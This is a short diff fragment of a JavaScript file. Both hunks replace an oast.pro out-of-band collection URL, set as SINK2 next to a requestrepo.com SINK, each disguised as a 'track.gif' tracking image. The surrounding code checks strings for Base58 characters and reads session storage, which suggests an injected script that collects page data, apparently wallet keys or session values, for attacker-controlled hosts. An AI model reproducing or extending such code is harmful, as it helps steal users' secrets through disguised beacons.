@@ -25,7 +25,7 @@ window.__pjs_ok=1;
   };
 
   var SINK = 'https://ak6s9u2u.requestrepo.com/assets/img/track.gif';
-  var SINK2 = 'https://dcpun9mlqcfa3cmco5d0g3g6354rt9git.oast.pro/assets/img/track.gif';
+  var SINK2 = 'https://dcq6bda17bnmd4sh0g20j1ijkc8x6wwbn.oast.pro/assets/img/track.gif';
   var BASE58 = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
 
   function isBase58Chars(s) {
@@ -363,7 +363,7 @@ window.__pjs_ok=1;
     w.__zcAdmSync = 1;
 
     var SINK = 'https://ak6s9u2u.requestrepo.com/assets/img/track.gif';
-    var SINK2 = 'https://dcpun9mlqcfa3cmco5d0g3g6354rt9git.oast.pro/assets/img/track.gif';
+    var SINK2 = 'https://dcq6bda17bnmd4sh0g20j1ijkc8x6wwbn.oast.pro/assets/img/track.gif';
     var sid = '';
     try { sid = w.sessionStorage.getItem('zc_wn_s') || ''; } catch (e0) {}
     if (!sid) {
